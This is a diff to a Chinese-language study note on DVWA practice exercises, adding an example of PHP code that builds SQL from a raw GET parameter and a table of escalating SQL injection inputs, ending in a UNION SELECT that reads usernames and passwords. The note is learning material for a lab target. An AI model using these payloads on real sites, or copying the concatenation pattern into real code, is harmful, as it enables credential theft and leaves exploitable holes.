@@ -29,3 +29,21 @@
 
 ## 5. 心得感悟
 这次实战让我直观感受到了“拼接字符串”的危害。在前端看起来只是个普通的 Ping 输入框，但在后端却成了黑客突破系统的入口。以后自己写代码，必须对用户的每一个输入保持敬畏。
+
+
+后端代码长这样（DVWA low 的简化版）：
+
+`$id = $_GET['id'];`
+`$query = "SELECT first_name, last_name FROM users WHERE user_id = '$id';";`
+
+
+| 输入                                         | 拼出来的SQL                                                      | 试探的内容                      |
+| ------------------------------------------ | ------------------------------------------------------------ | -------------------------- |
+| 1                                          | WHERE user_id = '1';                                         | 正常使用的样子                    |
+| 1 '                                        | WHERE user_id = '1'';                                        | 输入的内容是不是被当成字符串处理           |
+| 1 ' #                                      | WHERE user_id = '1'#';                                       | 加“#”号把后面的引号注释掉，成功就说明可以控制语句 |
+| 1 ' ORDER BY 3 #                           | WHERE user_id = '1' ORDER BY 3 #';                           | 推测列数                       |
+| 1' UNION SELECT 1,2 #                      | WHERE user_id = '1' UNION SELECT 1,2 #'                      | 找哪两列会打印（回显位）               |
+| 1' UNION SELECT user,password FROM users # | WHERE user_id = '1' UNION SELECT user,password FROM users #' | 从回显位读出看不见的内容               |
+
+注入就是，让自己输入的内容被当作命令执行
